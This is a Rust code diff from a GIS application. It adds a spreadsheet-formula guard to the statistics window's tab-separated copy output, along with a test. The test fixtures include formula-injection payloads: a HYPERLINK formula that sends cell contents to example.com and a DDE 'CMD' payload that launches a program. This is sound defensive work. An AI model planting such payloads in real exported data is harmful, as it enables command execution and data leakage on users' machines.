@@ -2607,7 +2607,8 @@ fn statistics_window(app: &mut RustGisApp, ctx: &egui::Context) {
             ui.add_space(4.0);
             if ui.button(tl!("Copy")).clicked() {
                 // The values as the answer holds them, not as the window rounds them, for a spreadsheet.
-                ui.ctx().copy_text(stats_tsv(&lines));
+                let numeric = st.answer.get("kind").and_then(Value::as_str) == Some("number");
+                ui.ctx().copy_text(stats_tsv(&lines, numeric));
             }
         });
     if let Some(shown) = shown.filter(|_| forward) {
@@ -2619,10 +2620,15 @@ fn statistics_window(app: &mut RustGisApp, ctx: &egui::Context) {
 }
 
 /// The statistics as tab-separated lines, one per statistic: a tab or line break inside a name
-/// or value (a text column's minimum, say) becomes a space so it can't split the pasted table.
-fn stats_tsv(lines: &[(String, String, String)]) -> String {
-    let cell = |s: &str| s.replace(['\t', '\r', '\n'], " ");
-    let text: Vec<String> = lines.iter().map(|(n, _, full)| format!("{}\t{}", cell(n), cell(full))).collect();
+/// or value (a text column's minimum, say) becomes a space so it can't split the pasted table,
+/// and formula-like text values get CSV export's leading apostrophe guard while numeric columns'
+/// computed numbers stay unguarded.
+fn stats_tsv(lines: &[(String, String, String)], numeric: bool) -> String {
+    let cell = |s: &str, guard: bool| {
+        let clean = s.replace(['\t', '\r', '\n'], " ");
+        if guard && rustgis_engine::data::io::csv_needs_guard(s) { format!("'{clean}") } else { clean }
+    };
+    let text: Vec<String> = lines.iter().map(|(n, _, full)| format!("{}\t{}", cell(n, true), cell(full, !numeric))).collect();
     text.join("\n")
 }
 
@@ -6197,10 +6203,29 @@ mod tests {
     fn a_tab_or_line_break_in_a_text_value_keeps_one_copied_line_per_statistic() {
         let text = json!({"kind": "text", "count": 2, "nulls": 0, "distinct": 2, "min": "a\tb", "max": "c\r\nd"});
         let lines = stats_lines(&text);
-        let copied = stats_tsv(&lines);
+        let copied = stats_tsv(&lines, false);
         assert_eq!(copied.lines().count(), lines.len());
         assert!(copied.lines().all(|l| l.matches('\t').count() == 1), "{copied}");
         assert!(copied.contains("a b") && copied.contains("c  d"), "{copied}");
+    }
+
+    #[test]
+    fn statistics_copy_guards_spreadsheet_formulas_and_keeps_ordinary_numbers() {
+        let formula = r#"=HYPERLINK("https://example.com/?x="&A1,"Lake Baikal")"#;
+        let text = json!({"kind": "text", "count": 3, "nulls": 0, "distinct": 3, "min": formula, "max": "+CMD|' /C calc'!A0"});
+        let copied = stats_tsv(&stats_lines(&text), false);
+        assert!(copied.contains(&format!("Minimum\t'{formula}")), "{copied}");
+        assert!(copied.contains("Maximum\t'+CMD|' /C calc'!A0"), "{copied}");
+        let leading_tab = json!({"kind": "text", "count": 2, "nulls": 0, "distinct": 2, "min": "\t=1+1", "max": "@SUM(A1)"});
+        let copied = stats_tsv(&stats_lines(&leading_tab), false);
+        assert!(copied.contains("Minimum\t' =1+1"), "{copied}");
+        assert!(copied.contains("Maximum\t'@SUM(A1)"), "{copied}");
+        let numbers = json!({"kind": "number", "count": 2, "nulls": 0, "skipped": 0, "sum": -0.123_456_789_012_345_66_f64,
+            "mean": -21.25, "min": -9_007_199_254_740_993_i64, "max": 7.5, "stdDev": 28.75});
+        let copied = stats_tsv(&stats_lines(&numbers), true);
+        assert!(copied.contains("Sum\t-0.12345678901234566"), "{copied}");
+        assert!(copied.contains("Minimum\t-9007199254740993"), "{copied}");
+        assert!(copied.contains("Maximum\t7.5"), "{copied}");
     }
 
     #[test]
